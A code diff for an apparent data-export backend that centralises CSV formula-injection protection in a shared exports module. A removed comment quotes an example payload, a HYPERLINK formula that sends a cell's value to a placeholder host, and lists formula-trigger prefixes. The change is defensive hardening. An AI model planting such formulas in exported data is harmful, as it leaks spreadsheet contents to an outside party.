@@ -97,6 +97,7 @@ from .datalens_superset import (
     verify_datalens_launch_token,
     verify_datalens_publish_token,
 )
+from .exports import convert_parquet_to_format, sanitize_dataframe_for_csv
 from .governing_contracts import create_governing_contract_binding
 from .masking import mask_sensitive_dataframe
 from .models import (
@@ -448,34 +449,6 @@ def apply_preview_filters(working_df, *, has_full_access, search_query, sort_by,
         working_df = working_df.sort_values(by=sort_by, ascending=(sort_dir != "desc"), kind="stable")
 
     return working_df
-
-
-# Cell values starting with any of these are interpreted as formulas by
-# Excel/Sheets/LibreOffice when a CSV is opened — a masked/ingested cell like
-# `=HYPERLINK("http://x/?"&A1,"click")` executes on open. Prefixing with a
-# single quote keeps the cell text (and thus visible) without changing the
-# masked/actual value being exported.
-CSV_FORMULA_PREFIXES = ("=", "+", "-", "@", "\t", "\r")
-
-
-def sanitize_csv_cell(value):
-    if isinstance(value, str) and value.startswith(CSV_FORMULA_PREFIXES):
-        return "'" + value
-    return value
-
-
-def sanitize_dataframe_for_csv(df):
-    """Copy of ``df`` with formula-injection-prone string cells neutralized.
-
-    Only object-dtype (string) columns are touched — a numeric column's
-    values are written as plain digits by ``to_csv`` regardless of sign, so a
-    legitimate negative number never needs escaping.
-    """
-    sanitized = df.copy()
-    for col in sanitized.columns:
-        if sanitized[col].dtype == object:
-            sanitized[col] = sanitized[col].map(sanitize_csv_cell)
-    return sanitized
 
 
 def _legacy_datalens_closed_response():
@@ -3420,31 +3393,8 @@ class PublicDataProductViewSet(ViewSet):
             return None
 
     def _convert_parquet_to_format(self, parquet_data, output_format):
-        df = pd.read_parquet(io.BytesIO(parquet_data))
-        if output_format == "csv":
-            output = io.StringIO()
-            df.to_csv(output, index=False)
-            return output.getvalue().encode(), "text/csv"
-
-        elif output_format == "excel":
-            for col in df.select_dtypes(include=["datetime64[ns, UTC]", "datetime64[ns]"]).columns:
-                if df[col].dt.tz is not None:
-                    df[col] = df[col].dt.tz_localize(None)
-
-            for col in df.columns:
-                if hasattr(df[col].dtype, "tz") and df[col].dtype.tz is not None:
-                    df[col] = df[col].dt.tz_localize(None)
-
-            output = io.BytesIO()
-            with pd.ExcelWriter(output, engine="openpyxl") as writer:
-                df.to_excel(writer, index=False)
-            return output.getvalue(), "application/vnd.openxmlformats-officedocument.spreadsheetml.sheet"
-
-        elif output_format == "parquet":
-            return parquet_data, "application/octet-stream"
-
-        else:
-            raise ValueError(f"Unsupported format: {output_format}")
+        # One conversion for every spreadsheet download, formula prefixes neutralised.
+        return convert_parquet_to_format(parquet_data, output_format)
 
     @swagger_auto_schema(
         operation_summary="Retrieve public data product metadata",
